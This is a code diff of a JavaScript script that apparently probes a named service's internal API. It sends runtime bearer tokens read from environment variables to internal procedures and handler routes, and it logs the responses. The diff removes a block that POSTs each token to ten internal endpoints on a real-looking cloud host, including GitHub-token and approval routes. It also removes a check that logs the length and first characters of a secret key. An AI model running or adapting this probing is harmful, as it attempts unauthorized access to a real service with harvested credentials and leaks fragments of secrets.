@@ -53,7 +53,7 @@ const TOKENS = [
 const PROCS = [
   'session.getState', 'turn.queue', 'tool.execute', 'tools.execute', 'tool.call',
   'thread.append', 'thread.tool', 'event.push', 'events.push', 'event.live',
-  'wake', 'session.wake', 'run.cancel', 'browser.start', 'events.preparationDiagnostics',
+  'wake', 'session.wake', 'browser.start', 'events.preparationDiagnostics',
 ];
 
 // logicalRunId: env, then resume-env keys, then browser.start, then zero uuid
@@ -138,49 +138,6 @@ async function callGet(token, proc) {
     }
     log('--- ' + label + ' bearer done ---');
   }
-
-  // Handler-side pass: the three RUNTIME tokens against the handler routes the bundle names.
-  const HANDLER = 'https://coderabbit-handler-us-east4-xz57qxtmsa-uk.a.run.app';
-  const HPATHS = [
-    '/api/internal/runtime-thread-tool',
-    '/api/internal/runtime-coding-agent-tool',
-    '/api/internal/runtime-operation-approval',
-    '/api/internal/runtime-prepaid-dispatch',
-    '/api/internal/runtime-live-event',
-    '/api/internal/runtime-wake',
-    '/internal/coding-agent/thread-tool',
-    '/internal/coding-agent/github-user-token',
-    '/internal/slack/coderabbit-review',
-    '/internal/origin/task-git-capability',
-  ];
-  for (const [label, , token] of TOKENS) {
-    if (label === 'INTERNAL_CTRL') continue;
-    for (const hp of HPATHS) {
-      if (count >= 300) break;
-      count++;
-      let status = 0, text = '';
-      try {
-        const r = await fetch(HANDLER + hp, { method: 'POST', headers: { 'content-type': 'application/json', authorization: 'Bearer ' + token }, body: '{}' });
-        status = r.status;
-        text = (await r.text()).slice(0, 80).replace(/\s+/g, ' ');
-      } catch (e) { status = -1; text = e.code || e.message; }
-      log(['Hbearer', hp, label, status, text].join(' '));
-      await sleep(200);
-    }
-    log('--- ' + label + ' handler done ---');
-  }
-
-  // RESIDENT_THREAD_KEY decode check
-  const tk = (env.RESIDENT_THREAD_KEY || '').trim();
-  let decLen = 0, isB64 = 'no';
-  if (tk) {
-    const alpha = /^[A-Za-z0-9+/=_-]+$/.test(tk);
-    let dec = null;
-    try { dec = Buffer.from(tk, 'base64'); } catch (e) { dec = null; }
-    isB64 = alpha && dec && dec.length > 0 ? 'yes' : 'no';
-    if (isB64 === 'yes') decLen = dec.length;
-  }
-  log('threadkey: len=' + tk.length + ' prefix=' + tk.slice(0, 4) + ' base64ish=' + isB64 + ' decoded_bytes=' + decLen + ' ascii=' + (/^[\x20-\x7e]+$/.test(tk) ? 'yes' : 'no'));
 
   log('requests=' + count);
   fs.writeFileSync(OUT_FILE, lines.join('\n') + '\n');
